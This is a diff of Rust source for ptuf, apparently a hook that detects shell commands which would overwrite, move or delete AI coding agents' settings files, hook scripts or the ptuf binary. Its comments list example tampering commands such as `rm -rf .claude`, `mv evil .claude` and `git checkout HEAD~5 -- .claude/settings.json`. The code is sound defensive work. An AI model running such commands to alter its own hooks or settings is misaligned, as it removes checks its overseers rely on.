@@ -5,12 +5,14 @@
 //! `decide` to populate [`crate::facts::Facts::protected`]. The actual
 //! `core.self_protection.*` rules live in `crate::rules::self_protection`.
 
+use std::borrow::Cow;
 use std::fs;
-use std::path::{Path, PathBuf};
+use std::path::{Component, Path, PathBuf};
 
 use crate::config::Config;
 use crate::config::scope::{EnvLookup, SystemEnv, layout_for};
 use crate::facts::path::canonicalize;
+use crate::facts::shell::{Budget, EXPANSION_BYTES, parse_inner_code};
 use crate::hook_input::HookInput;
 use serde_json::Value;
 
@@ -316,25 +318,20 @@ impl ProtectedPaths {
             }
         }
 
-        // Pre-cache `canonical_or_raw` on every target list so
-        // `match_path` only canonicalises the candidate. Symlinks
-        // collapse for files that exist; non-existent targets keep
-        // their raw form, which still matches a likewise non-existent
-        // candidate via byte equality.
         let binary = std::env::current_exe()
             .ok()
             .map(|p| canonicalize(&p).unwrap_or(p));
-        let configs = canonicalize_each(configs);
-        let plugins = canonicalize_each(config.plugin_paths.clone());
-        let claude_settings = canonicalize_each(claude_settings);
-        let codex_settings = canonicalize_each(codex_settings);
-        let hook_scripts = canonicalize_each(hook_scripts);
-        let copilot_settings = canonicalize_each(copilot_settings);
-        let kiro_settings = canonicalize_each(kiro_settings);
-        let pi_settings = canonicalize_each(pi_settings);
-        let opencode_settings = canonicalize_each(opencode_settings);
-        let cursor_settings = canonicalize_each(cursor_settings);
-        let cline_settings = canonicalize_each(cline_settings);
+        let configs = target_spellings(configs);
+        let plugins = target_spellings(config.plugin_paths.clone());
+        let claude_settings = target_spellings(claude_settings);
+        let codex_settings = target_spellings(codex_settings);
+        let hook_scripts = target_spellings(hook_scripts);
+        let copilot_settings = target_spellings(copilot_settings);
+        let kiro_settings = target_spellings(kiro_settings);
+        let pi_settings = target_spellings(pi_settings);
+        let opencode_settings = target_spellings(opencode_settings);
+        let cursor_settings = target_spellings(cursor_settings);
+        let cline_settings = target_spellings(cline_settings);
 
         Self {
             repo_root: repo_root.map(Path::to_path_buf),
@@ -389,6 +386,11 @@ impl ProtectedPaths {
             let kind = match cand {
                 Candidate::Exact(p) => self.match_path(p),
                 Candidate::Ancestor(p) => self.match_path(p).or_else(|| self.match_descendant(p)),
+                Candidate::Copied(p) => self.match_path(p).or_else(|| self.match_copied(p)),
+                Candidate::Contents(dir) => self.match_contents(dir),
+                Candidate::Unpacked(dir) => self
+                    .match_contents(dir)
+                    .or_else(|| self.match_unpacked(dir)),
                 Candidate::Basename(name) => self.match_basename(name),
                 Candidate::Suffix(tail) => self.match_suffix(tail),
                 Candidate::Glob(pattern, tree) => self.match_glob(pattern, *tree),
@@ -429,62 +431,143 @@ impl ProtectedPaths {
     /// satisfying `pred`.
     fn find_kind(&self, mut pred: impl FnMut(&Path) -> bool) -> Option<ProtectedKind> {
         self.tagged_targets()
-            .find(|(_, target)| pred(target))
+            .find(|(_, target)| pred(&fold_case(target, CASE_INSENSITIVE_FS)))
             .map(|(kind, _)| kind)
     }
 
     /// A protected path lives *under* `dir`, so removing or moving `dir`
     /// (`rm -rf .claude`, `mv ~/.config/ptuf x`) takes it along.
     fn match_descendant(&self, dir: &Path) -> Option<ProtectedKind> {
-        let lexical = lexical_normalize(dir);
         // `/` and `$HOME` are `core.filesystem.destructive-rm`'s domain;
         // claiming them here would only shadow that rule's reason.
         let home =
             crate::facts::path::resolve_with_env("~", None, &crate::config::scope::SystemEnv);
-        if lexical.parent().is_none() || lexical == home {
+        if dir.parent().is_none() || dir == home || climbs_out_of_dynamic(dir) {
             return None;
         }
-        let canonical = canonicalize(dir).ok();
+        let dirs = candidate_spellings(dir);
         self.find_kind(|target| {
-            (target.starts_with(&lexical) && target != lexical)
-                || canonical
-                    .as_deref()
-                    .is_some_and(|c| target.starts_with(c) && target != c)
+            dirs.iter()
+                .any(|dir| target.starts_with(dir) && target != dir)
         })
     }
 
+    /// A source copied as `dir` may be a directory, which then merges into
+    /// `dir`: protected files directly in it, or existing ones further
+    /// down, may be overwritten. A not yet existing file further down is
+    /// left out, or `cp -r tpl/.github .` would match on the Copilot hook
+    /// path of every repository.
+    fn match_copied(&self, dir: &Path) -> Option<ProtectedKind> {
+        self.match_overwritten(dir, |target, dir| {
+            target.parent() == Some(dir) || (target.starts_with(dir) && target.exists())
+        })
+    }
+
+    /// Files whose names ptuf cannot read are written into `dir`. The repo
+    /// root and `$HOME` receive such copies all the time (`cp "$f" .`), so
+    /// only directories dedicated to protected files count.
+    fn match_contents(&self, dir: &Path) -> Option<ProtectedKind> {
+        let dirs = candidate_spellings(dir);
+        if self
+            .shared_dirs()
+            .iter()
+            .any(|shared| dirs.contains(shared))
+        {
+            return None;
+        }
+        self.match_overwritten(dir, |target, dir| target.parent() == Some(dir))
+    }
+
+    /// The repo root and `$HOME`, in each of their spellings.
+    fn shared_dirs(&self) -> Vec<PathBuf> {
+        let home =
+            crate::facts::path::resolve_with_env("~", None, &crate::config::scope::SystemEnv);
+        std::iter::once(home.as_path())
+            .chain(self.repo_root.as_deref())
+            .flat_map(candidate_spellings)
+            .collect()
+    }
+
+    /// An archive unpacked into `dir` also writes its subdirectories, so
+    /// existing files further down count. A directory above the repo root
+    /// or `$HOME` (`tar -C ~/src`) is too wide to be aimed at them.
+    fn match_unpacked(&self, dir: &Path) -> Option<ProtectedKind> {
+        let dirs = candidate_spellings(dir);
+        let shared = self.shared_dirs();
+        if shared.iter().any(|s| dirs.iter().any(|d| s.starts_with(d))) {
+            return None;
+        }
+        self.match_overwritten(dir, |target, dir| {
+            target.starts_with(dir) && target.exists()
+        })
+    }
+
+    /// The first protected file `pred(target, dir)` holds for, with `dir`
+    /// in each of its spellings. The ptuf binary (also registered as a
+    /// hook command) shares `~/.cargo/bin` and the like with every other
+    /// tool, so it only counts when a copy names it.
+    fn match_overwritten(
+        &self,
+        dir: &Path,
+        pred: impl Fn(&Path, &Path) -> bool,
+    ) -> Option<ProtectedKind> {
+        let dirs = candidate_spellings(dir);
+        self.tagged_targets()
+            .filter(|(kind, target)| {
+                *kind != ProtectedKind::Binary
+                    && !(*kind == ProtectedKind::HookScript
+                        && target.file_stem().is_some_and(|stem| stem == "ptuf"))
+            })
+            .find(|(_, target)| {
+                let target = fold_case(target, CASE_INSENSITIVE_FS);
+                dirs.iter().any(|dir| pred(&target, dir))
+            })
+            .map(|(kind, _)| kind)
+    }
+
     fn match_suffix(&self, tail: &Path) -> Option<ProtectedKind> {
-        self.find_kind(|target| target.ends_with(tail))
+        let tail = fold_case(tail, CASE_INSENSITIVE_FS);
+        self.find_kind(|target| target.ends_with(&tail))
     }
 
     fn match_glob(&self, pattern: &Path, tree: bool) -> Option<ProtectedKind> {
-        let pattern = lexical_normalize(pattern);
-        self.find_kind(|target| path_glob_matches(&pattern, target, tree))
+        let patterns = spellings(pattern);
+        let shared = if ends_unread(pattern) {
+            self.shared_dirs()
+        } else {
+            Vec::new()
+        };
+        self.tagged_targets()
+            // `xargs -I% cp x/% ./%`: see `match_contents`.
+            .filter(|(_, target)| {
+                let target = fold_case(target, CASE_INSENSITIVE_FS);
+                !shared.iter().any(|dir| target.parent() == Some(dir))
+            })
+            .find(|(_, target)| {
+                // Folding changes what `[!C]` matches, so the pattern is
+                // also tried as written.
+                [false, CASE_INSENSITIVE_FS].into_iter().any(|fold| {
+                    let target = fold_case(target, fold);
+                    patterns
+                        .iter()
+                        .any(|p| path_glob_matches(&fold_case(p, fold), &target, tree))
+                })
+            })
+            .map(|(kind, _)| kind)
     }
 
     /// A relative write after a `cd` ptuf could not follow (`cd $X`,
     /// `cd -`): match on the file name alone.
     fn match_basename(&self, name: &std::ffi::OsStr) -> Option<ProtectedKind> {
-        self.find_kind(|target| target.file_name() == Some(name))
+        let name = fold_case(Path::new(name), CASE_INSENSITIVE_FS);
+        self.find_kind(|target| target.file_name() == Some(name.as_os_str()))
     }
 
-    /// Which protected file, if any, `candidate` names (string-equal or
-    /// equal after canonicalisation).
+    /// Which protected file, if any, `candidate` names, however it is
+    /// spelled and whether or not the file exists yet.
     pub(crate) fn match_path(&self, candidate: &Path) -> Option<ProtectedKind> {
-        // `candidate` is constant across every target list, so its
-        // `canonicalize` (a syscall) is computed lazily at most once
-        // per call instead of once per (candidate, target) pair.
-        let mut canon: Option<Option<PathBuf>> = None;
-        let mut matches = |target: &Path| {
-            if candidate == target {
-                return true;
-            }
-            canon
-                .get_or_insert_with(|| canonicalize(candidate).ok())
-                .as_deref()
-                == Some(target)
-        };
-        self.find_kind(|target| matches(target))
+        let candidates = candidate_spellings(candidate);
+        self.find_kind(|target| candidates.iter().any(|c| c == target))
     }
 }
 
@@ -610,16 +693,104 @@ fn collect_cline_paths(repo_root: Option<&Path>, home: Option<&Path>) -> Vec<Pat
     paths
 }
 
-/// Replace each entry with its `canonicalize().unwrap_or(self)` form
-/// so the target side never re-canonicalises during match-time. The
-/// helper is shared across every protected list; non-existent targets
-/// keep their raw form, which still matches a likewise non-existent
-/// candidate via byte equality.
-fn canonicalize_each(paths: Vec<PathBuf>) -> Vec<PathBuf> {
-    paths
-        .into_iter()
-        .map(|p| canonicalize(&p).unwrap_or(p))
-        .collect()
+fn target_spellings(paths: Vec<PathBuf>) -> Vec<PathBuf> {
+    let mut out: Vec<PathBuf> = paths.iter().flat_map(|p| spellings(p)).collect();
+    out.sort();
+    out.dedup();
+    out
+}
+
+/// The [`spellings`] of a candidate, ready to compare with the folded
+/// targets [`ProtectedPaths::find_kind`] hands out.
+fn candidate_spellings(path: &Path) -> [PathBuf; 3] {
+    spellings(path).map(|p| fold_case(&p, CASE_INSENSITIVE_FS).into_owned())
+}
+
+/// The forms of `path` without `.` / `..`, which differ when a symlink is
+/// involved: collapsed as text, resolved as the kernel would, and
+/// collapsed then resolved (the shell's own `cd link/..` drops `link`
+/// without following it, and the kernel resolves what is left).
+fn spellings(path: &Path) -> [PathBuf; 3] {
+    let lexical = crate::facts::path::normalize_components(path);
+    let collapsed = resolve_physical(&lexical);
+    let physical = if lexical == path {
+        collapsed.clone()
+    } else {
+        resolve_physical(path)
+    };
+    [lexical, physical, collapsed]
+}
+
+/// Whether a `..` follows a component only known at run time (`$DIR/..`):
+/// collapsing it would claim the directory above, which is not what the
+/// path names.
+fn climbs_out_of_dynamic(path: &Path) -> bool {
+    path.components()
+        .skip_while(|c| !c.as_os_str().to_string_lossy().contains(['$', '`']))
+        .any(|c| c == Component::ParentDir)
+}
+
+/// Symlinks followed before giving up, as in Linux path resolution.
+const MAX_SYMLINKS: usize = 40;
+
+/// Linux `PATH_MAX`, which counts the trailing NUL. The kernel rejects a
+/// path this long, so walking one would only cost time.
+const MAX_PATH_BYTES: usize = 4096;
+
+/// [`canonicalize`] for paths that need not exist: a protected file is often
+/// absent until someone creates it. Symlinks are followed (dangling ones
+/// too, since writing through one creates its target), and `..` after a
+/// missing directory drops that directory, because an earlier command may
+/// have created it by the time the path is used.
+fn resolve_physical(path: &Path) -> PathBuf {
+    if let Ok(canonical) = canonicalize(path) {
+        return canonical;
+    }
+    if path.as_os_str().len() >= MAX_PATH_BYTES {
+        return crate::facts::path::normalize_components(path);
+    }
+    let mut out = PathBuf::new();
+    let mut links = 0;
+    // Components still to walk, last one first.
+    let mut pending: Vec<PathBuf> = Vec::new();
+    push_components(path, &mut pending);
+    while let Some(part) = pending.pop() {
+        if part == Path::new("..") {
+            out.pop();
+            continue;
+        }
+        let next = out.join(part);
+        match fs::read_link(&next) {
+            Ok(target) if links < MAX_SYMLINKS => {
+                links += 1;
+                push_components(&target, &mut pending);
+            },
+            _ => out = next,
+        }
+    }
+    out
+}
+
+fn push_components(path: &Path, pending: &mut Vec<PathBuf>) {
+    pending.extend(
+        path.components()
+            .rev()
+            .filter(|c| !matches!(c, Component::CurDir))
+            .map(|c| PathBuf::from(c.as_os_str())),
+    );
+}
+
+/// Whether the platform's default filesystem ignores case, so that
+/// `~/.CLAUDE/settings.json` is the protected file.
+const CASE_INSENSITIVE_FS: bool = cfg!(any(target_os = "macos", windows));
+
+/// `path` with case differences removed when `insensitive`. Going through
+/// upper case also folds letters that only match there (`ſ` and `s`).
+fn fold_case(path: &Path, insensitive: bool) -> Cow<'_, Path> {
+    match path.to_str() {
+        Some(s) if insensitive => Cow::Owned(PathBuf::from(s.to_uppercase().to_lowercase())),
+        _ => Cow::Borrowed(path),
+    }
 }
 
 /// A path a hook call may write, and how it relates to protected paths.
@@ -629,6 +800,14 @@ enum Candidate {
     /// Removed or moved with everything under it (`rm -rf DIR`, `mv DIR
     /// x`): a protected path below it counts too.
     Ancestor(PathBuf),
+    /// Where a copied source of known name lands (`cp -r x/.claude .` →
+    /// `./.claude`).
+    Copied(PathBuf),
+    /// A directory that receives files of unknown names.
+    Contents(PathBuf),
+    /// A directory an archive is unpacked into: [`Self::Contents`], plus
+    /// its subdirectories.
+    Unpacked(PathBuf),
     /// A relative path written after an unresolvable `cd`; only its file
     /// name is known.
     Basename(std::ffi::OsString),
@@ -644,7 +823,11 @@ enum Candidate {
 }
 
 /// Writer heads whose positional arguments are write targets.
-const WRITER_HEADS: &[&str] = &["rm", "mv", "cp", "chmod", "chown", "tee", "ln", "sed"];
+/// Commands that copy or move sources to a destination are read by
+/// [`copy_targets`].
+const WRITER_HEADS: &[&str] = &[
+    "rm", "unlink", "shred", "truncate", "touch", "chmod", "chown", "chgrp", "tee", "sed",
+];
 
 /// Writer heads that rewrite their file arguments in place:
 /// `sponge FILE`, `patch FILE`, `ed FILE`, `ex FILE`.
@@ -672,12 +855,10 @@ fn edits_in_place(argv: &crate::facts::shell::Argv) -> bool {
     }
 }
 
-/// Writer heads that remove or move a directory tree.
-const TREE_WRITER_HEADS: &[&str] = &["rm", "mv"];
-
 /// `git` subcommands that overwrite or remove their pathspec arguments
 /// (`git checkout HEAD~5 -- .claude/settings.json`, `git rm FILE`).
-const GIT_PATH_WRITERS: &[&str] = &["checkout", "restore", "rm", "mv"];
+/// `git mv` is read by [`copy_targets`].
+const GIT_PATH_WRITERS: &[&str] = &["checkout", "restore", "rm"];
 
 fn candidate_targets<'a>(
     input: &HookInput,
@@ -732,12 +913,13 @@ fn bash_candidates(
     let start = ShellDir {
         cwd: base_dir.map(Path::to_path_buf),
         lost: false,
+        placeholders: Vec::new(),
     };
     walk_shell(
         bash,
         base_dir,
         start,
-        crate::facts::shell::NESTING_BUDGET,
+        Budget::new(&std::cell::Cell::new(EXPANSION_BYTES)),
         out,
     );
 }
@@ -747,57 +929,195 @@ struct ShellDir {
     cwd: Option<PathBuf>,
     /// Set once a `cd` target is not a literal path.
     lost: bool,
+    /// Placeholders of the `xargs -I X` calls this code runs under.
+    placeholders: Vec<String>,
+}
+
+/// Stands for text `xargs -I X` puts in place of `X`. A real argument
+/// cannot hold a NUL.
+const UNREAD: char = '\0';
+
+/// Whether the file name of `path` holds an unread part.
+fn ends_unread(path: &Path) -> bool {
+    path.file_name()
+        .is_some_and(|name| name.to_string_lossy().contains(UNREAD))
+}
+
+/// `word` with every placeholder replaced by [`UNREAD`].
+fn mark_unread(word: &str, placeholders: &[String]) -> String {
+    placeholders.iter().fold(word.to_owned(), |word, p| {
+        word.replace(p.as_str(), &UNREAD.to_string())
+    })
+}
+
+/// The text `xargs -I X` / `-i[X]` / `--replace[=X]` replaces in the
+/// command it runs. The last such option wins.
+fn xargs_placeholder(argv: &crate::facts::shell::Argv) -> Option<String> {
+    if argv.head_basename() != "xargs" {
+        return None;
+    }
+    let mut found = None;
+    let mut words = argv.args.iter().map(String::as_str);
+    while let Some(word) = words.next() {
+        if word == "--" || !word.starts_with('-') {
+            break;
+        }
+        if let Some(long) = word.strip_prefix("--") {
+            let (name, value) = long.split_once('=').unwrap_or((long, "{}"));
+            if "replace".starts_with(name) {
+                found = Some(value);
+            }
+            let takes_value = [
+                "arg-file",
+                "delimiter",
+                "max-args",
+                "max-chars",
+                "max-procs",
+                "process-slot-var",
+            ];
+            if !long.contains('=') && takes_value.iter().any(|v| v.starts_with(name)) {
+                words.next();
+            }
+            continue;
+        }
+        let Some(at) = word.find(|c| "adEeIiLlnPs".contains(c)) else {
+            continue;
+        };
+        let (flag, attached) = (word.as_bytes()[at], &word[at + 1..]);
+        match (flag, attached) {
+            (b'i', "") => found = Some("{}"),
+            (b'I', "") => found = words.next(),
+            (b'i' | b'I', _) => found = Some(attached),
+            // The value of these is optional, and only ever attached.
+            (b'e' | b'l', _) => {},
+            (_, "") => {
+                words.next();
+            },
+            _ => {},
+        }
+    }
+    found.filter(|p| !p.is_empty()).map(str::to_owned)
+}
+
+/// A command found in a pipeline, with the `xargs` placeholders its words
+/// may hold.
+struct Found<'a> {
+    /// The command without prefix wrappers.
+    argv: std::borrow::Cow<'a, crate::facts::shell::Argv>,
+    placeholders: Vec<String>,
+    /// Shell code to walk on its own: that of the outermost command
+    /// carrying any, since walking it reaches the code nested in it.
+    code: &'a [String],
+}
+
+/// [`crate::facts::shell::Argv::collect_commands`], keeping track of the
+/// `xargs -I` each command runs under.
+fn collect_commands<'a>(
+    argv: &'a crate::facts::shell::Argv,
+    placeholders: &[String],
+    walk_code: bool,
+    out: &mut Vec<Found<'a>>,
+) {
+    // Peel a privilege-escalation wrapper (`sudo rm ...`) so the writer
+    // head and its destinations are the inner command's.
+    let unwrapped = crate::facts::shell::unwrap_all_prefix_wrappers(argv);
+    let mut inner = placeholders.to_vec();
+    inner.extend(xargs_placeholder(&unwrapped));
+    out.push(Found {
+        argv: unwrapped,
+        placeholders: placeholders.to_vec(),
+        code: if walk_code { &argv.inner_code } else { &[] },
+    });
+    let walk_code = walk_code && argv.inner_code.is_empty();
+    for c in &argv.inner_argv {
+        collect_commands(c, &inner, walk_code, out);
+    }
+    for c in &argv.subst_argv {
+        collect_commands(c, placeholders, false, out);
+    }
 }
 
 fn walk_shell(
     bash: &crate::facts::shell::Bash,
     base_dir: Option<&Path>,
     start: ShellDir,
-    depth: usize,
+    budget: Budget<'_>,
     out: &mut Vec<Candidate>,
 ) {
     let env = &crate::config::scope::SystemEnv;
     let mut cwd = start.cwd;
     let mut lost_cwd = start.lost;
-    let push = |raw: &str, cwd: Option<&Path>, lost: bool, tree: bool, out: &mut Vec<Candidate>| {
-        let expanded = expand_cwd_references(raw, cwd);
-        let raw = expanded.as_str();
-        if let Some(name) = which_lookup(raw) {
-            out.push(Candidate::Basename(name.into()));
-            return;
-        }
-        let resolved = crate::facts::path::resolve_with_env(raw, cwd, env);
-        if let Some(tail) = literal_tail(raw) {
-            out.push(Candidate::Suffix(tail));
-        }
-        if raw.contains(['*', '?', '[']) {
-            out.push(Candidate::Glob(resolved.clone(), tree));
-        }
-        if lost
-            && !Path::new(raw).is_absolute()
-            && !raw.starts_with(['~', '$'])
-            && let Some(name) = Path::new(raw).file_name()
-        {
-            out.push(Candidate::Basename(name.to_os_string()));
-        }
-        out.push(if tree {
-            Candidate::Ancestor(resolved)
-        } else {
-            Candidate::Exact(resolved)
-        });
-    };
+    let push =
+        |raw: &str, cwd: Option<&Path>, lost: bool, reach: Reach, out: &mut Vec<Candidate>| {
+            // `rm -f ''` names no file; resolved, it would be the cwd itself.
+            if raw.is_empty() {
+                return;
+            }
+            let expanded = expand_cwd_references(raw, cwd);
+            let raw = expanded.as_str();
+            if let Some(name) = which_lookup(raw) {
+                out.push(Candidate::Basename(name.into()));
+                return;
+            }
+            let resolved = crate::facts::path::resolve_with_env(raw, cwd, env);
+            if let Some(tail) = literal_tail(raw) {
+                out.push(Candidate::Suffix(tail));
+            }
+            // The followed cwd may hold the glob (`cd .clau* && …`). An unread
+            // first part leaves the directory unknown.
+            if resolved.to_string_lossy().contains(['*', '?', '[', UNREAD])
+                && !raw.starts_with(UNREAD)
+            {
+                let pattern = resolved.clone();
+                out.push(match reach {
+                    // What lies under an unread name (`cp -r x/% ~/.config/%`)
+                    // is unknown.
+                    _ if ends_unread(&pattern) => Candidate::Glob(pattern, false),
+                    Reach::File => Candidate::Glob(pattern, false),
+                    Reach::Tree | Reach::Copied | Reach::Unpacked => Candidate::Glob(pattern, true),
+                    Reach::Contents | Reach::Renamed => Candidate::Glob(pattern.join("*"), false),
+                });
+            }
+            if lost
+                && !Path::new(raw).is_absolute()
+                && !raw.starts_with(['~', '$'])
+                && let Some(name) = Path::new(raw).file_name()
+            {
+                out.push(Candidate::Basename(name.to_os_string()));
+            }
+            out.push(match reach {
+                Reach::File => Candidate::Exact(resolved),
+                Reach::Tree => Candidate::Ancestor(resolved),
+                Reach::Copied => Candidate::Copied(resolved),
+                // Into an existing directory the source keeps its own name,
+                // which `Copied` covers.
+                Reach::Renamed if resolved.is_dir() => return,
+                Reach::Contents | Reach::Renamed => Candidate::Contents(resolved),
+                Reach::Unpacked => Candidate::Unpacked(resolved),
+            });
+        };
     for pipe in &bash.segments {
         // Each command with whether it is a pipeline stage itself rather
         // than a payload of one; `collect_commands` yields the stage first.
         let cmds = pipe.commands.iter().flat_map(|c| {
-            let mut nested = Vec::new();
-            c.collect_commands(&mut nested);
-            nested.into_iter().enumerate().map(|(i, a)| (i == 0, a))
+            let mut found = Vec::new();
+            collect_commands(c, &start.placeholders, true, &mut found);
+            found.into_iter().enumerate().map(|(i, f)| (i == 0, f))
         });
-        for (direct, outer) in cmds {
-            // Peel a privilege-escalation wrapper (`sudo rm ...`) so the
-            // writer head and its destinations are the inner command's.
-            let argv = crate::facts::shell::unwrap_all_prefix_wrappers(outer);
+        let mut codes = Vec::new();
+        for (direct, found) in cmds {
+            codes.extend(
+                found
+                    .code
+                    .iter()
+                    .map(|code| (code, found.placeholders.clone())),
+            );
+            let mut argv = found.argv;
+            if !found.placeholders.is_empty() {
+                for word in &mut argv.to_mut().args {
+                    *word = mark_unread(word, &found.placeholders);
+                }
+            }
             let head = argv.head_basename();
             // A `cd` inside a payload (`bash -c 'cd …'`, `$(cd …)`) runs in
             // a child shell and never moves this one; payload code is
@@ -807,11 +1127,19 @@ fn walk_shell(
             }
             if matches!(head, "cd" | "pushd") {
                 match argv.positional().next() {
-                    Some(dir) if !dir.starts_with(['$', '+', '-']) => {
+                    Some(dir) if !dir.starts_with(['$', '+', '-']) && !dir.contains(UNREAD) => {
                         let next = crate::facts::path::resolve_with_env(dir, cwd.as_deref(), env);
-                        cwd = Some(next);
+                        // The shell drops `link/..` without following
+                        // `link`, unless told to be physical.
+                        cwd = Some(if argv.args.iter().any(|a| a == "-P") {
+                            resolve_physical(&next)
+                        } else {
+                            crate::facts::path::normalize_components(&next)
+                        });
                     },
                     Some(_) => lost_cwd = true,
+                    // `cd ''` stays, `cd $EMPTY` goes home.
+                    None if argv.args.iter().any(String::is_empty) => lost_cwd = true,
                     // Bare `cd` goes home.
                     None => cwd = Some(crate::facts::path::resolve_with_env("~", None, env)),
                 }
@@ -821,16 +1149,37 @@ fn walk_shell(
                 || EDITOR_WRITER_HEADS.contains(&head)
                 || edits_in_place(&argv)
             {
-                let tree = TREE_WRITER_HEADS.contains(&head);
+                let reach = if head == "rm" {
+                    Reach::Tree
+                } else {
+                    Reach::File
+                };
+                let read_only = reference_file(&argv);
                 for a in argv.positional() {
-                    push(a, cwd.as_deref(), lost_cwd, tree, out);
+                    if !read_only.is_some_and(|r| std::ptr::eq(r, a)) {
+                        push(a, cwd.as_deref(), lost_cwd, reach, out);
+                    }
                 }
             }
+            if head == "dd" {
+                for a in argv.args.iter().filter_map(|a| a.strip_prefix("of=")) {
+                    push(a, cwd.as_deref(), lost_cwd, Reach::File, out);
+                }
+            }
+            for (a, reach) in copy_targets(head, &argv.args)
+                .into_iter()
+                .chain(git_mv_targets(&argv))
+                .chain(option_outputs(&argv))
+                .chain(tar_targets(&argv))
+                .chain(unzip_target(&argv))
+            {
+                push(&a, cwd.as_deref(), lost_cwd, reach, out);
+            }
             for a in fetcher_outputs(&argv) {
-                push(&a, cwd.as_deref(), lost_cwd, false, out);
+                push(&a, cwd.as_deref(), lost_cwd, Reach::File, out);
             }
             for a in git_path_writes(&argv) {
-                push(a, cwd.as_deref(), lost_cwd, false, out);
+                push(a, cwd.as_deref(), lost_cwd, Reach::File, out);
             }
         }
         // Redirect targets in this segment, resolved against the
@@ -841,22 +1190,468 @@ fn walk_shell(
         for r in &pipe.redirects {
             if !matches!(r.op, crate::facts::shell::RedirectOp::Heredoc)
                 && !r.target.is_empty()
-                && (moved || r.target.contains(['$', '*', '?', '[']))
+                && (moved
+                    || !start.placeholders.is_empty()
+                    || r.target.contains(['$', '*', '?', '[']))
             {
-                push(&r.target, cwd.as_deref(), lost_cwd, false, out);
+                let target = mark_unread(&r.target, &start.placeholders);
+                push(&target, cwd.as_deref(), lost_cwd, Reach::File, out);
             }
         }
-        if let Some(next) = depth.checked_sub(1) {
-            for code in pipe.commands.iter().flat_map(|c| &c.inner_code) {
-                let inner = crate::facts::shell::parse(code);
+        if let Some(next) = budget.deeper() {
+            for (code, placeholders) in codes {
+                let inner = parse_inner_code(code, next);
                 let start = ShellDir {
                     cwd: cwd.clone(),
                     lost: lost_cwd,
+                    placeholders,
                 };
                 walk_shell(&inner, base_dir, start, next, out);
             }
         }
     }
+}
+
+/// The file `touch -r` / `truncate -r` / `chmod --reference` only reads.
+fn reference_file(argv: &crate::facts::shell::Argv) -> Option<&str> {
+    let short = matches!(argv.head_basename(), "touch" | "truncate");
+    argv.args
+        .windows(2)
+        .find(|w| {
+            w[0] == "--reference"
+                || (short
+                    && w[0].ends_with('r')
+                    && w[0].starts_with('-')
+                    && !w[0].starts_with("--"))
+        })
+        .map(|w| w[1].as_str())
+}
+
+/// How far a write reaches from the path it names.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum Reach {
+    /// The path itself.
+    File,
+    /// The path and everything under it (`rm -rf DIR`, `mv DIR x`).
+    Tree,
+    /// The path, or files merged into it when the source is a directory.
+    Copied,
+    /// Files of unknown names inside the path.
+    Contents,
+    /// [`Self::Contents`], at any depth (`tar -C DIR`).
+    Unpacked,
+    /// [`Self::Contents`] when the path is not an existing directory: the
+    /// source directory itself is renamed to it (`mv evil .claude`).
+    Renamed,
+}
+
+const RSYNC_SHORT_VALUES: &str = "efBMT@";
+
+/// Commands that write sources to a destination, with the short and long
+/// options that take a separate value. Without the value options,
+/// `install x DEST -m 644` would read `644` as the destination.
+const COPY_HEADS: &[(&str, &str, &[&str])] = &[
+    ("cp", "tS", &["--target-directory", "--suffix"]),
+    ("mv", "tS", &["--target-directory", "--suffix"]),
+    ("ln", "tS", &["--target-directory", "--suffix"]),
+    (
+        "install",
+        "tSmogfB",
+        &[
+            "--target-directory",
+            "--suffix",
+            "--mode",
+            "--owner",
+            "--group",
+            "--strip-program",
+        ],
+    ),
+    ("scp", "cDFiJloPSX", &[]),
+    (
+        "rsync",
+        RSYNC_SHORT_VALUES,
+        &[
+            "--address",
+            "--backup-dir",
+            "--block-size",
+            "--bwlimit",
+            "--checksum-choice",
+            "--chmod",
+            "--chown",
+            "--compare-dest",
+            "--compress-choice",
+            "--compress-level",
+            "--contimeout",
+            "--copy-dest",
+            "--debug",
+            "--exclude",
+            "--exclude-from",
+            "--files-from",
+            "--filter",
+            "--groupmap",
+            "--iconv",
+            "--include",
+            "--include-from",
+            "--info",
+            "--link-dest",
+            "--log-file",
+            "--log-file-format",
+            "--max-delete",
+            "--max-size",
+            "--min-size",
+            "--modify-window",
+            "--out-format",
+            "--partial-dir",
+            "--password-file",
+            "--port",
+            "--protocol",
+            "--remote-option",
+            "--rsh",
+            "--rsync-path",
+            "--skip-compress",
+            "--sockopts",
+            "--suffix",
+            "--temp-dir",
+            "--timeout",
+            "--usermap",
+        ],
+    ),
+];
+
+/// What a copy command writes: the destination, `DEST/<source name>` for
+/// each source (the destination may be a directory), and the sources
+/// themselves when the command removes them. `cp` and `ln` sources count
+/// too: a hard or symbolic link is a second way to write the file.
+fn copy_targets(head: &str, args: &[String]) -> Vec<(String, Reach)> {
+    let Some((_, short_values, long_values)) = COPY_HEADS.iter().find(|(h, ..)| *h == head) else {
+        return Vec::new();
+    };
+    let remote = matches!(head, "rsync" | "scp");
+    let mut positional: Vec<&str> = Vec::new();
+    let mut target_dir: Option<&str> = None;
+    let mut recursive = matches!(head, "mv" | "ln");
+    let mut onto = false;
+    let mut keep_path = false;
+    let mut delete = false;
+    let mut makes_dirs = false;
+    let mut remove_sources = head == "mv";
+    let mut words = args.iter().map(String::as_str);
+    while let Some(a) = words.next() {
+        if a == "--" {
+            positional.extend(words.by_ref());
+        } else if a.starts_with("--") {
+            let (name, inline) = a.split_once('=').map_or((a, None), |(n, v)| (n, Some(v)));
+            // GNU tools accept any unambiguous prefix (`--target=DIR`);
+            // `--strip` is an option of its own.
+            if long_values
+                .iter()
+                .any(|v| *v == name || (!remote && name != "--strip" && v.starts_with(name)))
+            {
+                let value = inline.or_else(|| words.next());
+                if !remote && "--target-directory".starts_with(name) {
+                    target_dir = value;
+                }
+            }
+            recursive |= matches!(name, "--recursive" | "--archive");
+            onto |= name == "--no-target-directory";
+            keep_path |= matches!(name, "--parents" | "--relative");
+            delete |= name == "--del" || name.starts_with("--delete");
+            remove_sources |= name == "--remove-source-files";
+            makes_dirs |= name == "--directory";
+        } else if let Some(cluster) = a.strip_prefix('-').filter(|c| !c.is_empty()) {
+            for (i, c) in cluster.char_indices() {
+                if short_values.contains(c) {
+                    let attached = &cluster[i + c.len_utf8()..];
+                    let value = if attached.is_empty() {
+                        words.next()
+                    } else {
+                        Some(attached)
+                    };
+                    if c == 't' {
+                        target_dir = value;
+                    }
+                    break;
+                }
+                recursive |= matches!(c, 'r' | 'R' | 'a');
+                onto |= c == 'T';
+                makes_dirs |= head == "install" && c == 'd';
+                keep_path |= head == "rsync" && c == 'R';
+            }
+        } else {
+            positional.push(a);
+        }
+    }
+    positional.retain(|a| !is_unexpanded_brace_word(a));
